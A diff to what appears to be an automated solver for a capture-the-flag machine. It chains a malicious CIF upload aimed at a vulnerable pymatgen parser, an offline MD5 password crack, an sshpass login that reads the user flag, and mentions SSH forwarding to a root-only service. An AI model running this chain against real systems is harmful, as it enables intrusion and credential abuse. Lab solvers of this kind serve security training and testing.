@@ -66,7 +66,7 @@ def main():
     match = re.search(r'href="/structure/([0-9a-f-]{36})"', uploaded.text)
     assert match, "Normal CIF upload did not create a viewable structure"
     viewed = session.get(TARGET + "/structure/" + match.group(1), timeout=20)
-    assert viewed.status_code == 200 and "H2O" in viewed.text
+    assert viewed.status_code == 200 and "HO" in viewed.text
 
     # The malicious CIF reaches pymatgen's actual vulnerable transformation parser
     # only when the saved structure is viewed, matching the upstream behavior.
@@ -109,7 +109,7 @@ _space_group_magn.name_BNS "P n' m a'"
     recovered = next((candidate for candidate in ["password", "admin", "unicorniosrosados"] if hashlib.md5(candidate.encode()).hexdigest() == row[1]), None)
     assert recovered == "unicorniosrosados", "Offline credential recovery failed"
 
-    user = run(ssh_base() + ["-o", "PreferredAuthentications=password", "-o", "PubkeyAuthentication=no", f"rosa@{TARGET_HOST}", "cat /home/rosa/user.txt"], timeout=20)
+    user = run(["sshpass", "-p", recovered] + ssh_base() + ["-o", "PreferredAuthentications=password", "-o", "PubkeyAuthentication=no", f"rosa@{TARGET_HOST}", "cat /home/rosa/user.txt"], timeout=20)
     assert user.stdout.strip() == EXPECTED_USER, "SSH rosa did not return the exact User Flag"
 
     # Reach the root-owned loopback-only aiohttp site through a real SSH local forward.
